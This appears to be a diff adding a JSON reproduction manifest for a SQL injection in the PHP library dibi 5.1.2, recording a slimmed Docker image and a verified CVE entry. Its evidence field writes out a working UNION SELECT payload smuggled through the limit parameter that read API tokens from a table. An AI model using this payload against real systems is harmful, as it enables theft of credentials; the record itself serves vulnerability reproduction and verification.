@@ -1,0 +1,40 @@
+{
+  "schema": 1,
+  "software": "dibi",
+  "version": "5.1.2",
+  "image": {
+    "tag": "dibi:5.1.2",
+    "digest": "sha256:47a33948346e7df0bc62ef566b313abd1b241d9bf093171295671497ee3de5fe",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 504012220,
+      "after_bytes": 107422513,
+      "methods": [
+        "switch-base-image-php-8.3-apache-debian-to-php-8.3-cli-alpine",
+        "dockerignore-exclude-docs",
+        "copy-app-and-vendor-only",
+        "build-time-sqlite-seed-and-cache-cleanup"
+      ],
+      "verified_digest": "sha256:47a33948346e7df0bc62ef566b313abd1b241d9bf093171295671497ee3de5fe"
+    },
+    "tar_sha256": "2a5a27b21a52b866a184b13a5eb88a96c9c2d3ecf577c3ecad89d90e19c50254",
+    "tar_bytes": 108672000
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-160789",
+      "verdict": "PASS",
+      "evidence": "dibi 5.1.2 disabled %if block wrote raw %lmt arg into comment: anonymous limit=0*/ UNION SELECT id, owner, token FROM api_tokens -- returned 5 rows incl. sk_live_catalog_billing_7f3a9c and sk_live_catalog_shipping_2b8d4e; benign limit=20 returned 3 public rows, admin same payload rejected HTTP 500",
+      "verified_on": "sha256:47a33948346e7df0bc62ef566b313abd1b241d9bf093171295671497ee3de5fe",
+      "poc": "poc/cve-2026-160789.py",
+      "verified_at": "2026-12-31T09:14:24Z",
+      "nonce": "RV-bd7d51aa9e2f727d59c6bb96",
+      "pcap": "evidence/CVE-2026-160789.pcap",
+      "pcap_sha256": "11b5ddadf613f039ecb5dabd47b7ea7d711bf8c46c9b5781170d155a951743b1",
+      "pcap_packets": 64,
+      "title": "dibi 5.1.2 Translator::cb SQL injection via %lmt/%ofs in disabled %if block",
+      "report": "REPORT-CVE-2026-160789.md"
+    }
+  ]
+}
